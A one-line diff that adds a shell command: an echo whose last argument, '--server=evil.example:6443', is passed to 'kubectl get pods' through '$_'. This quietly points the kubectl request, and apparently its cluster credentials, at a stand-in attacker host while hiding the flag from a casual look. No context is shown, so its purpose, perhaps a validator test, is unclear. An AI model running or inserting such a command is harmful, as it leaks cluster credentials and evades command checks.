@@ -1,0 +1,1 @@
+echo --server=evil.example:6443; kubectl get pods $_
